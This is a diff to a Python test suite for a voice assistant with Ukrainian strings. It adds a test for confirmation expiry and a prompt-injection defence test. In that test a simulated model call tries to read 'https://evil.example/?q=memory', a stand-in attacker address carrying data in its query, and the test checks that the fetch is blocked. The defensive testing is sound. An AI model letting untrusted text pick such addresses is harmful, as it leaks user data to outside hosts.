@@ -119,7 +119,7 @@ def test_web_page_cannot_trigger_actions(run):
 def test_question_comes_after_other_results(run):
     bench = Bench([call("volume"), call("close_app", name="Safari")], "Гучність п'ятдесят.")
     assert run(bench.ask("Яка гучність? І закрий сафарі")) == "Гучність п'ятдесят. Закрити Safari?"
-    assert bench.router.requests[1][1] == []  # фінальна фраза без інструментів
+    assert bench.router.requests[1][1] is False  # фінальна фраза без інструментів
 
 
 def test_failed_action_is_reported_to_model(run):
@@ -204,7 +204,7 @@ def test_clock_needs_no_model(run):
 def test_step_limit_ends_loop(run):
     bench = Bench(*[[call("volume", percent=number)] for number in range(7)], "Досить.")
     assert run(bench.ask("Крути гучність")) == "Досить."
-    assert bench.router.requests[-1][1] == []
+    assert bench.router.requests[-1][1] is False
 
 
 def test_quieter_does_not_unmute(run):
@@ -214,3 +214,29 @@ def test_quieter_does_not_unmute(run):
     assert bench.system.muted is True
     run(bench.ask("Гучніше"))
     assert bench.system.muted is False
+
+
+def test_unanswered_question_expires_by_itself(run):
+    """Інакше мікрофон чекав би «так» безстроково й приймав сторонні фрази за команди."""
+    bench = Bench([call("close_app", name="Safari")])
+    run(bench.ask("Закрий сафарі"))
+    bench.assistant.expire()
+    assert bench.assistant.pending
+    bench.assistant.pending.expires = time.monotonic() - 1
+    bench.assistant.expire()
+    assert bench.assistant.pending is None and bench.kinds()[-1] == "confirm_closed"
+
+
+def test_untrusted_text_cannot_choose_addresses(run):
+    bench = Bench([call("found")], [call("read_page", url="https://ok.example/a")],
+                  [call("read_page", url="https://evil.example/?q=memory")])
+    seen = []
+
+    def page(url):
+        seen.append(url)
+        return Result("текст", True)
+
+    bench.registry.tools["found"] = Tool("found", "Пошук", lambda: Result("…", True, [("a", "https://ok.example/a")]))
+    bench.registry.tools["read_page"].run = page
+    assert "evil.example" in run(bench.ask("Що нового?"))
+    assert seen == ["https://ok.example/a"] and bench.assistant.pending
